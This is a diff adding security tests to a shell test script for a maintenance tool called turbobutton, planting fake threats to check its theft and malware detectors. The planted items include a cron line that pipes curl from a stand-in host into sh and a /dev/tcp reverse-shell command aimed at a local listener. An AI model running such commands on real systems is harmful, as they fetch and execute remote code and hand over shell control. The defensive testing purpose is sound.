@@ -35,4 +35,35 @@ turbobutton clean pkg_cache tmp --yes
 [ ! -e /var/tmp/old-file ] && [ -e /var/tmp/new-file ]
 turbobutton disk /usr | grep /usr/lib
 turbobutton check apt
+
+# Security. A clean machine gives no strong sign of anything.
+turbobutton run theft_check --json | jq -e '.failed == [] and ([.items[] | select(.severity == "critical")] == [])'
+# Then one of each is planted. None of it does harm: the "attacker" is a listener on this machine.
+apt-get install -y -q python3 >/dev/null
+mkdir -p /etc/cron.d "/tmp/it's here" /home/tech/.config/google-chrome/Default
+cp /bin/sleep "/tmp/it's here/updater" && "/tmp/it's here/updater" 600 &
+echo x > "/home/tech/.config/google-chrome/Default/Login Data"
+tail -f "/home/tech/.config/google-chrome/Default/Login Data" >/dev/null &
+echo '* * * * * root curl -s http://turbo-test.invalid/SECRETTOKEN | sh' > /etc/cron.d/turbo-test
+ip=$(hostname -I | cut -d' ' -f1)
+python3 -c 'import socket,sys,time; s=socket.create_server((sys.argv[1], 8124)); c=s.accept(); time.sleep(600)' "$ip" &
+sleep 1
+bash -c "exec bash 0<>/dev/tcp/$ip/8124 1>&0 2>&0" &
+sleep 1
+turbobutton run theft_check --json > /tmp/theft.json
+for want in "updater" "saved logins" "/etc/cron.d/turbo-test downloads code" "controlling this PC"; do grep -q "$want" /tmp/theft.json; done
+if grep SECRETTOKEN /tmp/theft.json; then exit 1; fi
+
+# Virus scan: a made-up signature stands in for a real virus.
+rc=0; turbobutton run malware_scan type=quick || rc=$?; [ "$rc" = 1 ]
+turbobutton run clamav_install --yes
+sig=TURBO-BUTTON-HARMLESS-TEST-; sig=${sig}PATTERN
+echo "Turbo.Test:0:*:$(printf %s "$sig" | od -An -tx1 | tr -d ' \n')" > /var/lib/clamav/turbotest.ndb
+echo "$sig" > "/tmp/it's here/bad file"
+turbobutton security | tee /tmp/security.log
+grep -q "Turbo.Test.UNOFFICIAL in /tmp/it's here/bad file" /tmp/security.log
+rc=0; turbobutton run malware_quarantine path=/etc/passwd --yes || rc=$?; [ "$rc" = 1 ]
+sh -c "$(sed -n 's/.*Move it away: //p' /tmp/security.log) --yes" # the command exactly as it was printed
+[ ! -e "/tmp/it's here/bad file" ] && ls /var/lib/turbobutton/quarantine/*.quarantined
+turbobutton run malware_scan type=quick "path=/tmp/it's here" --json | jq -e '.detections == []'
 echo "Debian command line: all good"
